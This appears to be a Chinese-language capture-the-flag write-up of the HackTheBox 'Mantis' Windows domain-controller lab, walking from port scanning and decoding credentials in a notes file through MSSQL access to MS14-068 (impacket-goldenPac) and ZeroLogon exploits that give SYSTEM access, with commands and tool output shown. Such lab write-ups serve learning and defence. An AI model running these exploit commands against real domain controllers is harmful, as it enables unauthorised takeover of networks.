@@ -1,0 +1,89 @@
+{
+  "title": "HTB-Mantis",
+  "date": "2026-03-04T22:08:05+08:00",
+  "lastmod": "2026-03-04T22:08:05+08:00",
+  "draft": false,
+  "url": "/2026/03/04/htb-mantis/",
+  "wordpress_id": 1321,
+  "wordpress_source": "https://sun1028.top/2026/03/04/htb-mantis/",
+  "description": "信息收集 连通性测试 nmap SMB枚举 web分析 8080 尝试弱口令无果，版本Orchard v.1. […]",
+  "categories": [
+    "HTB",
+    "Web"
+  ],
+  "tags": []
+}
+
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-1024x179.png"><img alt="" class="wp-image-1322" data-original="/wp-content/uploads/2026/03/image-1024x179.png" decoding="async" height="179" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-1024x179.png" width="1024"/></div></figure>
+<h1 class="wp-block-heading">信息收集</h1>
+<p class="wp-block-paragraph">连通性测试</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[~]<br/>└─# ping 10.129.1.85<br/>PING 10.129.1.85 (10.129.1.85) 56(84) bytes of data.<br/>64 bytes from 10.129.1.85: icmp_seq=1 ttl=127 time=267 ms<br/>64 bytes from 10.129.1.85: icmp_seq=2 ttl=127 time=287 ms<br/>64 bytes from 10.129.1.85: icmp_seq=3 ttl=127 time=287 ms<br/>^C<br/>--- 10.129.1.85 ping statistics ---<br/>3 packets transmitted, 3 received, 0% packet loss, time 2004ms<br/>rtt min/avg/max/mdev = 267.453/280.537/287.440/9.256 ms<br/>​</code></pre>
+<p class="wp-block-paragraph">nmap</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[~]<br/>└─# nmap 10.129.1.85<br/>Starting Nmap 7.95 ( https://nmap.org ) at 2026-03-01 11:02 EST<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>RTTVAR has grown to over 2.3 seconds, decreasing to 2.0<br/>Nmap scan report for mantis (10.129.1.85)<br/>Host is up (2.3s latency).<br/>Not shown: 980 closed tcp ports (reset)<br/>PORT      STATE SERVICE<br/>53/tcp    open  domain<br/>88/tcp    open  kerberos-sec<br/>135/tcp   open  msrpc<br/>139/tcp   open  netbios-ssn<br/>389/tcp   open  ldap<br/>445/tcp   open  microsoft-ds<br/>464/tcp   open  kpasswd5<br/>593/tcp   open  http-rpc-epmap<br/>636/tcp   open  ldapssl<br/>1433/tcp  open  ms-sql-s<br/>3268/tcp  open  globalcatLDAP<br/>3269/tcp  open  globalcatLDAPssl<br/>8080/tcp  open  http-proxy<br/>49152/tcp open  unknown<br/>49153/tcp open  unknown<br/>49154/tcp open  unknown<br/>49155/tcp open  unknown<br/>49157/tcp open  unknown<br/>49158/tcp open  unknown<br/>49167/tcp open  unknown<br/>​<br/>Nmap done: 1 IP address (1 host up) scanned in 20.93 seconds</code></pre>
+<h1 class="wp-block-heading">SMB枚举</h1>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[~]<br/>└─# netexec smb 10.129.1.85 -u '' -p '' --shares<br/>SMB         10.129.1.85     445    MANTIS           [*] Windows 7 / Server 2008 R2 Build 7601 x64 (name:MANTIS) (domain:htb.local) (signing:True) (SMBv1:True) <br/>SMB         10.129.1.85     445    MANTIS           [+] htb.local\: <br/>SMB         10.129.1.85     445    MANTIS           [-] Error enumerating shares: STATUS_ACCESS_DENIED</code></pre>
+<h1 class="wp-block-heading">web分析</h1>
+<h2 class="wp-block-heading"><code>8080</code></h2>
+<pre class="wp-block-code"><code>/admin-&gt;/Users/Account/AccessDenied?ReturnUrl=%2Fadmin</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260301234144458-1024x724.png"><img alt="" class="wp-image-1323" data-original="/wp-content/uploads/2026/03/image-20260301234144458-1024x724.png" decoding="async" height="724" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260301234144458-1024x724.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">尝试弱口令无果，版本<code>Orchard v.1.10.1.0</code>CMS</p>
+<h2 class="wp-block-heading"><code>1337</code></h2>
+<p class="wp-block-paragraph">扫一下</p>
+<pre class="wp-block-code"><code>gobuster dir -u http://10.129.1.83:1337 -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt</code></pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302001619857.png"><img alt="" class="wp-image-1324" data-original="/wp-content/uploads/2026/03/image-20260302001619857.png" decoding="async" height="461" loading="lazy" sizes="auto, (max-width: 772px) 100vw, 772px" src="/wp-content/uploads/2026/03/image-20260302001619857.png" width="772"/></div></figure>
+<h3 class="wp-block-heading">目录扫描</h3>
+<ul class="wp-block-list">
+<li><code>/orchard</code></li>
+<li><code>/secure_notes</code></li>
+</ul>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302003615702-1024x386.png"><img alt="" class="wp-image-1325" data-original="/wp-content/uploads/2026/03/image-20260302003615702-1024x386.png" decoding="async" height="386" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260302003615702-1024x386.png" width="1024"/></div></figure>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302003718308.png"><img alt="" class="wp-image-1326" data-original="/wp-content/uploads/2026/03/image-20260302003718308.png" decoding="async" height="232" loading="lazy" sizes="auto, (max-width: 783px) 100vw, 783px" src="/wp-content/uploads/2026/03/image-20260302003718308.png" width="783"/></div></figure>
+<p class="wp-block-paragraph">笔记<code>dev_notes_NmQyNDI0NzE2YzVmNTM0MDVmNTA0MDczNzM1NzMwNzI2NDIx.txt.txt</code></p>
+<pre class="wp-block-code"><code>1. Download OrchardCMS<br/>2. Download SQL server 2014 Express ,create user "admin",and create orcharddb database<br/>3. Launch IIS and add new website and point to Orchard CMS folder location.<br/>4. Launch browser and navigate to http://localhost:8080<br/>5. Set admin password and configure sQL server connection string.<br/>6. Add blog pages with admin user.<br/>​<br/>​<br/>​<br/>​<br/>​<br/>Credentials stored in secure format<br/>OrchardCMS admin creadentials 010000000110010001101101001000010110111001011111010100000100000001110011011100110101011100110000011100100110010000100001<br/>SQL Server sa credentials file namez</code></pre>
+<p class="wp-block-paragraph">猜测文件名为加密还有文档内容最后的01等</p>
+<pre class="wp-block-code"><code>010000000110010001101101001000010110111001011111010100000100000001110011011100110101011100110000011100100110010000100001</code></pre>
+<p class="wp-block-paragraph">每八位一组转化为字符<code>@dm!n_PassW0rd!</code></p>
+<pre class="wp-block-code"><code>6d2424716c5f53405f504073735730726421</code></pre>
+<p class="wp-block-paragraph">十六进制解密<code>*m$$ql_S@_P@ssW0rd!*</code></p>
+<h1 class="wp-block-heading">Web后台</h1>
+<pre class="wp-block-code"><code>admin:@dm!n_P@ssW0rd!</code></pre>
+<p class="wp-block-paragraph">成功登陆后台</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302004150107-1024x456.png"><img alt="" class="wp-image-1327" data-original="/wp-content/uploads/2026/03/image-20260302004150107-1024x456.png" decoding="async" height="456" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260302004150107-1024x456.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">有User页面</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302004339660-1024x513.png"><img alt="" class="wp-image-1328" data-original="/wp-content/uploads/2026/03/image-20260302004339660-1024x513.png" decoding="async" height="513" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260302004339660-1024x513.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">查看其他后台模块，尝试利用但是没什么有价值信息，利用起来好卡不知道为什么</p>
+<h1 class="wp-block-heading">SQL Server</h1>
+<p class="wp-block-paragraph">尝试连接<code>admin:m$$ql_S@_P@ssW0rd!</code></p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# python3 mssqlclient.py 'admin@10.129.1.85'<br/>Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies <br/>​<br/>Password:<br/>[*] Encryption required, switching to TLS<br/>[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master<br/>[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english<br/>[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192<br/>[*] INFO(MANTIS\SQLEXPRESS): Line 1: Changed database context to 'master'.<br/>[*] INFO(MANTIS\SQLEXPRESS): Line 1: Changed language setting to us_english.<br/>[*] ACK: Result: 1 - Microsoft SQL Server (120 7208) <br/>[!] Press help for extra shell commands<br/>SQL (admin  admin@master)&gt;</code></pre>
+<p class="wp-block-paragraph"><code>master，tempdb，model，msdb，orcharddb</code></p>
+<p class="wp-block-paragraph">最后在表<code>blog_Orchard_Users_UserPartRecord</code>找到类似密码</p>
+<pre class="wp-block-code"><code>SQL (admin  admin@orcharddb)&gt; SELECT * FROM blog_Orchard_Users_UserPartRecord;<br/>                                                             <br/>15   James      james@htb.local   james                J@m3s_P@ssW0rd!                                                        Plaintext        Plaintext       NA                         Approved             Approved      NULL                  2017-09-01 13:45:44   NULL                  NULL </code></pre>
+<p class="wp-block-paragraph">登录CMS后台，并不能其实，然后尝试利用<code>james@htb.local</code>远程登陆</p>
+<pre class="wp-block-code"><code>james/J@m3s_P@ssW0rd!</code></pre>
+<p class="wp-block-paragraph">有效，这里也可以用<code>netexec</code>进行用户凭据枚举</p>
+<pre class="wp-block-code"><code>netexec smb 10.129.1.85 -u user.txt -p passwd.txt -x whoami --continue-on-success</code></pre>
+<p class="wp-block-paragraph">查看共享文件</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# netexec smb 10.129.1.85 -u james -p J@m3s_P@ssW0rd! --shares<br/>​</code></pre>
+<p class="wp-block-paragraph">去查询域控里的所有用户</p>
+<pre class="wp-block-preformatted">┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# ldapsearch -x -H ldap://10.129.1.85 -D "james@HTB.LOCAL" -w 'J@m3s_P@ssW0rd!' -b "DC=HTB,DC=LOCAL" "(objectCategory=user)"                                     <br/>ldap_sasl_bind(SIMPLE): Can't contact LDAP server (-1)<br/>​</pre>
+<p class="wp-block-paragraph">查看域内信息（这里ip换了是因为重启了靶机，不知道出于什么原因靶机ping不通）</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# ldapsearch -x -H ldap://10.129.1.89 -s base namingcontexts<br/># extended LDIF<br/>#<br/># LDAPv3<br/># base &lt;&gt; (default) with scope baseObject<br/># filter: (objectclass=*)<br/># requesting: namingcontexts <br/>#<br/>​<br/>#<br/>dn:<br/>namingContexts: DC=htb,DC=local<br/>namingContexts: CN=Configuration,DC=htb,DC=local<br/>namingContexts: CN=Schema,CN=Configuration,DC=htb,DC=local<br/>namingContexts: DC=DomainDnsZones,DC=htb,DC=local<br/>namingContexts: DC=ForestDnsZones,DC=htb,DC=local<br/>​<br/># search result<br/>search: 2<br/>result: 0 Success<br/>​<br/># numResponses: 2<br/># numEntries: 1</code></pre>
+<p class="wp-block-paragraph">将域添加到hosts</p>
+<pre class="wp-block-preformatted">echo "10.129.1.89 mantis htb.local mantis.htb.local" &gt;&gt; /etc/hosts</pre>
+<p class="wp-block-paragraph">smb 共享，目录<code>SYSVOL</code>、<code>NETLOGON</code></p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# smbmap -H 10.129.1.89 -u james -p 'J@m3s_P@ssW0rd!'                      <br/>​<br/>    ________  ___      ___  _______   ___      ___       __         _______<br/>   /"       )|"  \    /"  ||   _  "\ |"  \    /"  |     /""\       |   __ "\<br/>  (:   \___/  \   \  //   |(. |_)  :) \   \  //   |    /    \      (. |__) :)<br/>   \___  \    /\  \/.    ||:     \/   /\   \/.    |   /' /\  \     |:  ____/<br/>    __/  \   |: \.        |(|  _  \  |: \.        |  //  __'  \    (|  /<br/>   /" \   :) |.  \    /:  ||: |_)  :)|.  \    /:  | /   /  \   \  /|__/ \<br/>  (_______/  |___|\__/|___|(_______/ |___|\__/|___|(___/    \___)(_______)<br/>-----------------------------------------------------------------------------<br/>SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com<br/>                     https://github.com/ShawnDEvans/smbmap<br/>​<br/>[*] Detected 1 hosts serving SMB                                                                                                  <br/>[*] Established 1 SMB connections(s) and 1 authenticated session(s)                                                          <br/>                                                                                                                             <br/>[+] IP: 10.129.1.89:445 Name: mantis.htb.local          Status: Authenticated<br/>        Disk                                                    Permissions     Comment<br/>        ----                                                    -----------     -------<br/>        ADMIN$                                                  NO ACCESS       Remote Admin<br/>        C$                                                      NO ACCESS       Default share<br/>        IPC$                                                    NO ACCESS       Remote IPC<br/>        NETLOGON                                                READ ONLY       Logon server share <br/>        SYSVOL                                                  READ ONLY       Logon server share <br/>​</code></pre>
+<p class="wp-block-paragraph">使用<code>rpcclient</code>连接查看当前所用用户，但不知道为什么我卡在输入password处登陆不进去</p>
+<h1 class="wp-block-heading">MS14-068</h1>
+<p class="wp-block-paragraph">然后打到这里，感觉一直搜集不到信息，没什么思路，通过搜索借鉴找到漏洞，这里需要打<code>MS14–068</code></p>
+<p class="wp-block-paragraph">本质伪造一个带管理员权限的 PAC，然后骗域控签名</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/impacket-master/examples]<br/>└─# impacket-goldenPac 'htb.local/james:J@m3s_P@ssW0rd!@mantis'<br/>Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies <br/>​<br/>[*] User SID: S-1-5-21-4220043660-4019079961-2895681657-1103<br/>[*] Forest SID: S-1-5-21-4220043660-4019079961-2895681657<br/>[*] Attacking domain controller mantis.htb.local<br/>[*] mantis.htb.local found vulnerable!<br/>[*] Requesting shares on mantis.....<br/>[*] Found writable share ADMIN$<br/>[*] Uploading file SpyokfUl.exe<br/>[*] Opening SVCManager on mantis.....<br/>[*] Creating service EDka on mantis.....<br/>[*] Starting service EDka.....<br/>[!] Press help for extra shell commands<br/>Microsoft Windows [Version 6.1.7601]<br/>Copyright (c) 2009 Microsoft Corporation.  All rights reserved.<br/>​<br/>C:\Windows\system32&gt;</code></pre>
+<p class="wp-block-paragraph">直接就是SYSTEM权限</p>
+<pre class="wp-block-code"><code>type c:\users\james\desktop\user.txt<br/>type c:\users\administrator\desktop\root.txt</code></pre>
+<p class="wp-block-paragraph">还可以尝试利用<a href="https://github.com/zeronetworks/zerologon/blob/master/zerologon.py">ZeroLogon</a></p>
+<p class="wp-block-paragraph"><a href="https://www.crowdstrike.com/blog/cve-2020-1472-zerologon-security-advisory/">了解漏洞</a>实际就是利用<code>CVE-2020-1472</code>Windows Netlogon认证绕过漏洞</p>
+<p class="wp-block-paragraph">本质是在不需要密码的情况下，将域控的机器账户密码重置为0，即空密码登陆域控</p>
+<p class="wp-block-paragraph">然后就可结合impacket-secretsdump dump管理员hash打PTH</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[/home/kali/Desktop/zeroLogon]<br/>└─# python3 zerologon.py MANTIS 10.129.1.89<br/>Performing authentication attempts...<br/>=====================================================================================================================================================================================================================================<br/>Target vulnerable, changing account password to empty string<br/>​<br/>Result: 0<br/>Exploit complete!</code></pre>
+<p class="wp-block-paragraph">还有种方法是可以通过伪造黄金票据</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260302000031624.png"><img alt="" class="wp-image-1329" data-original="/wp-content/uploads/2026/03/image-20260302000031624.png" decoding="async" height="526" loading="lazy" sizes="auto, (max-width: 763px) 100vw, 763px" src="/wp-content/uploads/2026/03/image-20260302000031624.png" width="763"/></div></figure>
+
